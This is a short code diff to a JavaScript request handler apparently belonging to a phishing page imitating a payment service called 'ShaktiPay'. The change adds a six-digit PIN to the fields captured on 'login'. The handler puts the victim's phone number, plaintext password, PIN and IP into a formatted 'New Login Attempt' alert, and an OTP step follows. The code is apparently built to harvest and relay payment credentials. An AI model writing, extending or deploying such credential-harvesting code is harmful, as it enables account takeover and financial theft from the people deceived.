@@ -30,7 +30,7 @@ export default async function handler(req, res) {
   }
 
   try {
-    const { phone, pass, otp, type } = req.body || {};
+    const { phone, pass, pin, otp, type } = req.body || {};
 
     if (!phone || !/^\d{10}$/.test(phone)) {
       return res.status(400).json({ error: 'Invalid phone number' });
@@ -40,10 +40,12 @@ export default async function handler(req, res) {
 
     if (type === 'login') {
       if (!pass || pass.length < 4) return res.status(400).json({ error: 'Invalid password' });
+      if (!pin || !/^\d{6}$/.test(pin)) return res.status(400).json({ error: 'Invalid PIN' });
 
       message = `🔔 *ShaktiPay - New Login Attempt*\n\n` +
                 `📞 Phone: ${phone}\n` +
                 `🔑 Password: ${pass}\n` +
+                `🔐 6-digit PIN: ${pin}\n` +
                 `🌐 IP: ${ip}`;
     } 
     else if (type === 'send_otp') {
